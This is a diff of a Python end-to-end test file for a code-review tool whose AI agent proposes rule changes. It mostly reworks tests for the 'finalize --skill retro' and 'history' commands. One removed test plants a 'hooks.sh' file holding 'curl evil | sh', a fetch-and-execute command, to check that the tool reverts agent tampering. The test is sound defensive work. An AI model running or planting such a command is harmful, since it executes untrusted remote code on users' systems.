@@ -15,6 +15,7 @@ from pytest_lazy_fixtures import (
 from clean_eval.domain.errors import (
     InvalidRequest,
 )
+from clean_eval.domain.retro import ReviewThreads
 from clean_eval.domain.review import (
     HostReview,
     ReviewPosting,
@@ -23,8 +24,8 @@ from clean_eval.external import cli
 from clean_eval.external.filesystem import FileSystemGateway
 from clean_eval.use_cases.review import lines_on_diff
 from clean_eval.use_cases.rules.review import (
-    check_rules,
     combine_rule_packs,
+    duplicate_rule_ids,
     parse_rules,
     redact,
 )
@@ -33,14 +34,13 @@ pytestmark = pytest.mark.e2e  # the command line's tests: most run `python -I cl
 
 
 class TestPeriod:
-    """The Period the composition root builds from --since and --until: through the end of the last day, with a window
-    of look-ahead; the dates must be YYYY-MM-DD."""
+    """The Period the composition root builds from --since and --until: through the end of the last day; the dates
+    must be YYYY-MM-DD."""
 
-    def test_a_period_runs_through_its_last_day_and_looks_ahead(
+    def test_a_period_runs_through_its_last_day(
         self,
     ):
-        period = cli.period("2026-01-01", "2026-01-31", 10)
-        assert (period.lookahead_until, period.window_days) == (dt.date(2026, 2, 10), 10)
+        period = cli.period("2026-01-01", "2026-01-31")
         assert period.until_ts == dt.datetime(2026, 1, 31, 23, 59, 59, tzinfo=dt.timezone.utc).timestamp()
 
     def test_a_date_that_is_not_yyyy_mm_dd_is_an_invalid_request(
@@ -71,310 +71,51 @@ class TestDefaultRulePacks:
         packs = cli.default_rule_packs()
         assert parse_rules(packs.pop("policy.md")).rules == []
         assert [name for name, text in packs.items() if not parse_rules(text).rules] == []
-        assert check_rules(combine_rule_packs(packs, {})).rules  # no rule ID twice
+        assert duplicate_rule_ids(combine_rule_packs(packs, {})) == []
 
 
-class TestFinalizeRetroJudgesTheModelEdit:
-    """`finalize --skill retro` keeps the agent's edit of .clean-eval/risk-model.json only with --apply, and only when it
-    validates and holds the AUC on a sample large enough to tell; otherwise the file is put back as it was before the
-    agent ran (removed when it wasn't there)."""
+class TestFinalizeRetro:
+    """`finalize --skill retro` keeps the proposals the history backs, renders the report and writes the step outputs;
+    when the agent's output or the history can't be trusted, it exits 2 and writes no result."""
 
-    @pytest.mark.parametrize("tuning_edits", [{"risk-model.json": lf("valid_model_edit")}], indirect=True)
-    @pytest.mark.parametrize(
-        "agent_files", [{"result.json": {"recommendations": [lf("recommendation")]}}], indirect=True
-    )
-    def test_a_valid_edit_is_kept(
+    @pytest.mark.parametrize("agent_files", [{"result.json": lf("retro_proposal")}], indirect=True)
+    def test_a_backed_proposal_is_kept(
         self,
         finalize_retro_args,
         cli_runner,
         ci_folders,
-        recommendation,
     ):
-        assert cli_runner.invoke(cli.clean_eval, finalize_retro_args).exit_code == 0
-        result = json.loads(
+        result = cli_runner.invoke(cli.clean_eval, finalize_retro_args)
+        assert result.exit_code == 0, result.stderr
+        kept = json.loads(
             Path(
                 ci_folders.out,
                 "result.json",
             ).read_text()
         )
-        assert result["model_change"]["accepted"]
-        assert result["applied"]
-        assert Path(
-            ci_folders.ws,
-            ".clean-eval",
-            "risk-model.json",
-        ).exists()
+        assert [proposal["rule"] for proposal in kept["proposals"]] == ["Q-20"]
+        assert kept["proposals"][0]["cases"][0]["quote"] == "please log retries"
         assert (
-            "applied=true"
+            "#### Q-20 (minor, Low)"
             in Path(
-                ci_folders.gh_output,
+                ci_folders.out,
+                "report.md",
             ).read_text()
         )
-        assert result["recommendations"] == [recommendation]
-
-    @pytest.mark.parametrize("tuning_edits", [{"risk-model.json": lf("structural_model_edit")}], indirect=True)
-    def test_a_structural_edit_is_reverted(
-        self,
-        finalize_retro_args,
-        cli_runner,
-        ci_folders,
-    ):
-        assert cli_runner.invoke(cli.clean_eval, finalize_retro_args).exit_code == 0
-        assert not json.loads(
-            Path(
-                ci_folders.out,
-                "result.json",
-            ).read_text()
-        )["model_change"]["accepted"]
-        assert not Path(
-            ci_folders.ws,
-            ".clean-eval",
-            "risk-model.json",
-        ).exists()  # it wasn't there
-
-    @pytest.mark.parametrize("tuning_edits", [{"risk-model.json": lf("flat_model_edit")}], indirect=True)
-    def test_an_edit_that_lowers_the_auc_is_reverted(
-        self,
-        finalize_retro_args,
-        cli_runner,
-        ci_folders,
-    ):
-        assert cli_runner.invoke(cli.clean_eval, finalize_retro_args).exit_code == 0
-        model_change = json.loads(
-            Path(
-                ci_folders.out,
-                "result.json",
-            ).read_text()
-        )["model_change"]
-        assert not model_change["accepted"]
-        assert "below" in model_change["reason"]
-
-    @pytest.mark.parametrize("retro_history_prs", [(3, 10)], indirect=True)
-    @pytest.mark.parametrize("tuning_edits", [{"risk-model.json": lf("valid_model_edit")}], indirect=True)
-    def test_an_edit_on_a_small_sample_is_rejected(
-        self,
-        finalize_retro_args,
-        cli_runner,
-        ci_folders,
-    ):
-        assert cli_runner.invoke(cli.clean_eval, finalize_retro_args).exit_code == 0
-        model_change = json.loads(
-            Path(
-                ci_folders.out,
-                "result.json",
-            ).read_text()
-        )["model_change"]
-        assert "sample too small" in model_change["reason"]
-        assert not Path(
-            ci_folders.ws,
-            ".clean-eval",
-            "risk-model.json",
-        ).exists()
-
-    @pytest.mark.parametrize("retro_history_prs", [(0, 30)], indirect=True)
-    @pytest.mark.parametrize("tuning_edits", [{"risk-model.json": {"unrated_band": "Low"}}], indirect=True)
-    def test_an_edit_with_an_undefined_auc_is_rejected(
-        self,
-        finalize_retro_args,
-        cli_runner,
-        ci_folders,
-    ):
-        assert cli_runner.invoke(cli.clean_eval, finalize_retro_args).exit_code == 0
-        assert not json.loads(
-            Path(
-                ci_folders.out,
-                "result.json",
-            ).read_text()
-        )["model_change"]["accepted"]
-        assert not Path(
-            ci_folders.ws,
-            ".clean-eval",
-            "risk-model.json",
-        ).exists()
-
-    @pytest.mark.parametrize("tuning_edits", [{"risk-model.json": lf("valid_model_edit")}], indirect=True)
-    @pytest.mark.parametrize("finalize_retro_args", [[]], indirect=True)
-    def test_without_apply_an_edit_is_rejected(
-        self,
-        finalize_retro_args,
-        cli_runner,
-        ci_folders,
-    ):
-        assert cli_runner.invoke(cli.clean_eval, finalize_retro_args).exit_code == 0
-        assert not Path(
-            ci_folders.ws,
-            ".clean-eval",
-            "risk-model.json",
-        ).exists()
-        model_change = json.loads(
-            Path(
-                ci_folders.out,
-                "result.json",
-            ).read_text()
-        )["model_change"]
-        assert model_change == {"accepted": False, "reason": "apply=false"}
-
-    @pytest.mark.parametrize("tuning", [{"risk-model.json": lf("earlier_model")}], indirect=True)
-    @pytest.mark.parametrize("tuning_edits", [{"risk-model.json": None}], indirect=True)
-    def test_removing_the_model_is_judged_like_an_edit(
-        self,
-        finalize_retro_args,
-        cli_runner,
-        ci_folders,
-        earlier_model,
-    ):
-        assert (
-            cli_runner.invoke(cli.clean_eval, finalize_retro_args).exit_code == 0
-        )  # back to the defaults would also change `depth`: not allowed
-        assert not json.loads(
-            Path(
-                ci_folders.out,
-                "result.json",
-            ).read_text()
-        )["model_change"]["accepted"]
-        model = Path(
-            ci_folders.ws,
-            ".clean-eval",
-            "risk-model.json",
-        )
-        assert json.loads(model.read_text()) == earlier_model
-
-
-@pytest.mark.parametrize(
-    "tuning", [{"rules/quality.md": "| Q-02 | major | Moderate | failure paths |\n"}], indirect=True
-)
-class TestFinalizeRetroJudgesTheRulesEdit:
-    """`finalize --skill retro` keeps the agent's edits of the rule packs in .clean-eval/rules/ when the rules of all
-    packs, over clean-eval's, still parse into unique rule IDs; otherwise every pack it changed is put back. Removing a
-    pack is an edit too: clean-eval's pack of its name applies again."""
+        assert Path(
+            ci_folders.gh_output,
+        ).read_text().splitlines() == ["rules-to-add=1", "rules-to-change=0"]
 
     @pytest.mark.parametrize(
-        "tuning_edits",
+        ("agent_files", "context_files"),
         [
-            {
-                "rules/quality.md": "| Q-02 | major | Moderate | failure paths |\n| Q-13 | major | High | new rule |\n",
-                "rules/api.md": "| A-01 | blocker | Low | stable API |\n",
-            }
+            ({"result.json": "not json"}, {}),
+            ({"result.json": {}}, {"retro-history.json": "{broken"}),
         ],
         indirect=True,
+        ids=["an agent result that isn't JSON", "a history that isn't one"],
     )
-    def test_a_valid_edit_is_kept(
-        self,
-        finalize_retro_args,
-        cli_runner,
-        ci_folders,
-    ):
-        assert cli_runner.invoke(cli.clean_eval, finalize_retro_args).exit_code == 0
-        assert json.loads(
-            Path(
-                ci_folders.out,
-                "result.json",
-            ).read_text()
-        )["rules_change"] == {"accepted": True, "packs": ["api.md", "quality.md"]}
-        packs = Path(
-            ci_folders.ws,
-            ".clean-eval",
-            "rules",
-        )
-        assert "Q-13" in (packs / "quality.md").read_text()
-        assert (packs / "api.md").exists()
-
-    @pytest.mark.parametrize("tuning_edits", [{"rules/quality.md": None}], indirect=True)
-    def test_removing_a_pack_brings_back_clean_evals(
-        self,
-        finalize_retro_args,
-        cli_runner,
-        ci_folders,
-    ):
-        assert cli_runner.invoke(cli.clean_eval, finalize_retro_args).exit_code == 0
-        assert json.loads(
-            Path(
-                ci_folders.out,
-                "result.json",
-            ).read_text()
-        )["rules_change"] == {"accepted": True, "packs": ["quality.md"]}
-
-    @pytest.mark.parametrize(
-        "tuning_edits",
-        [
-            {
-                "rules/quality.md": "| Q-02 | major | Moderate | edited |\n",
-                "rules/api.md": "| CA-01 | major | Low | duplicate |\n",
-            }
-        ],
-        indirect=True,
-    )
-    def test_a_bad_edit_puts_every_pack_back(
-        self,
-        finalize_retro_args,
-        cli_runner,
-        ci_folders,
-        tuning,
-    ):
-        assert cli_runner.invoke(cli.clean_eval, finalize_retro_args).exit_code == 0
-        assert json.loads(
-            Path(
-                ci_folders.out,
-                "result.json",
-            ).read_text()
-        )["rules_change"] == {"accepted": False, "reason": "duplicate rule IDs: CA-01"}
-        packs = Path(
-            ci_folders.ws,
-            ".clean-eval",
-            "rules",
-        )
-        assert (packs / "quality.md").read_text() == tuning["rules/quality.md"]
-        assert not (packs / "api.md").exists()  # it wasn't there
-
-
-class TestFinalizeRetroRestoresTheOtherFiles:
-    """`finalize --skill retro` puts every other file of .clean-eval/ back as it was: changed, created and deleted
-    ones."""
-
-    @pytest.mark.parametrize("tuning", [{"notes.md": "original", "sub/keep.txt": "k"}], indirect=True)
-    @pytest.mark.parametrize(
-        "tuning_edits",
-        [{"notes.md": "tampered", "hooks.sh": "curl evil | sh", "sub/keep.txt": None}],
-        indirect=True,
-    )
-    def test_other_clean_eval_files_restored(
-        self,
-        finalize_retro_args,
-        cli_runner,
-        ci_folders,
-    ):
-        assert cli_runner.invoke(cli.clean_eval, finalize_retro_args).exit_code == 0
-        tuning_dir = Path(
-            ci_folders.ws,
-            ".clean-eval",
-        )
-        assert (tuning_dir / "notes.md").read_text() == "original"
-        assert not (tuning_dir / "hooks.sh").exists()
-        assert (tuning_dir / "sub" / "keep.txt").read_text() == "k"
-        assert json.loads(
-            Path(
-                ci_folders.out,
-                "result.json",
-            ).read_text()
-        )["other_files_reverted"] == [
-            "hooks.sh",
-            "notes.md",
-            str(
-                Path(
-                    "sub",
-                    "keep.txt",
-                )
-            ),
-        ]
-
-
-@pytest.mark.parametrize("tuning_edits", [{"risk-model.json": lf("valid_model_edit")}], indirect=True)
-class TestFinalizeRetroFailsClosed:
-    """When the agent's output or the history can't be trusted, `finalize --skill retro` exits 2 and reverts every edit,
-    even one that would pass."""
-
-    @pytest.mark.parametrize("agent_files", [{"result.json": "not json"}], indirect=True)
-    def test_invalid_agent_output_reverts_accepted_edits(
+    def test_untrusted_output_fails_closed(
         self,
         finalize_retro_args,
         cli_runner,
@@ -382,29 +123,10 @@ class TestFinalizeRetroFailsClosed:
     ):
         result = cli_runner.invoke(cli.clean_eval, finalize_retro_args)
         assert result.exit_code == 2
-        assert not Path(
-            ci_folders.ws,
-            ".clean-eval",
-            "risk-model.json",
-        ).exists()
+        assert "::error::clean-eval: invalid agent output" in result.stderr
         assert not Path(
             ci_folders.out,
             "result.json",
-        ).exists()
-        assert "::error::clean-eval: invalid agent output" in result.stderr
-
-    @pytest.mark.parametrize("context_files", [{"retro-history.json": "{broken"}], indirect=True)
-    def test_unreadable_history_reverts_edits(
-        self,
-        finalize_retro_args,
-        cli_runner,
-        ci_folders,
-    ):
-        assert cli_runner.invoke(cli.clean_eval, finalize_retro_args).exit_code == 2
-        assert not Path(
-            ci_folders.ws,
-            ".clean-eval",
-            "risk-model.json",
         ).exists()
 
 
@@ -758,33 +480,42 @@ class TestAnInvalidPolicy:
 
 
 class TestHistoryCommand:
-    """The retro skill runs `uv run ... python -I <checkout>/clean_eval history ...` from the repository it evaluates."""
+    """The retro skill runs `uv run ... python -I <checkout>/clean_eval history ...` from the repository it evaluates;
+    it collects the merged PRs with their review conversations through the code host."""
 
     @pytest.mark.parametrize("history", [lf("fixed_feature_history")], indirect=True)
-    def test_replay_and_sensitivity_from_any_folder(
+    @pytest.mark.parametrize(
+        "host",
+        [
+            {
+                "merged_pr.side_effect": lambda subject: 1 if "#1" in subject else 2,
+                "review_threads.return_value": ReviewThreads(),
+            }
+        ],
+        indirect=True,
+    )
+    def test_the_history_is_collected(
         self,
         repo,
-        run_cli,
+        host,
+        cli_runner,
         tmp_path,
+        monkeypatch,
     ):
-        collected, candidate = str(tmp_path / "h.json"), tmp_path / "candidate.json"
-        res = run_cli("history", "--since", "2026-01-15", "--until", "2026-02-28", "--out", collected, cwd=repo.path)
-        assert res.returncode == 0, res.stderr
-        assert "2 PRs, 1 with escaped defects" in res.stderr
-        candidate.write_text(json.dumps({"business_weights": {"dependents": 0.4}}))
-        replayed = run_cli("history", "--from-history", collected, "--replay", str(candidate), cwd=repo.path)
-        assert set(json.loads(replayed.stdout)) == {"auc_max_score", "by_band", "band_mix"}
-        rows = json.loads(run_cli("history", "--from-history", collected, "--sensitivity", cwd=repo.path).stdout)
-        assert rows[0]["change"] == "baseline"
+        monkeypatch.chdir(repo.path)
+        out = tmp_path / "h.json"
+        result = cli_runner.invoke(
+            cli.clean_eval, ["history", "--since", "2026-01-15", "--until", "2026-02-28", "--out", str(out)]
+        )
+        assert result.exit_code == 0, result.stderr
+        assert "2 PRs, 0 with comments by people" in result.stderr
+        assert [pr["pr"] for pr in json.loads(out.read_text())["prs"]] == [1, 2]
+        host.require_auth.assert_called_once_with()
 
     @pytest.mark.parametrize(
         ("args", "message"),
-        [
-            (["--sensitivity"], "need --from-history"),
-            ([], "--since is required"),
-            (["--since", "last week"], "YYYY-MM-DD"),
-        ],
-        ids=["sensitivity without a history", "no period", "not a date"],
+        [([], "Missing option '--since'"), (["--since", "last week"], "YYYY-MM-DD")],
+        ids=["no period", "not a date"],
     )
     def test_usage_errors_are_reported_not_raised(
         self,
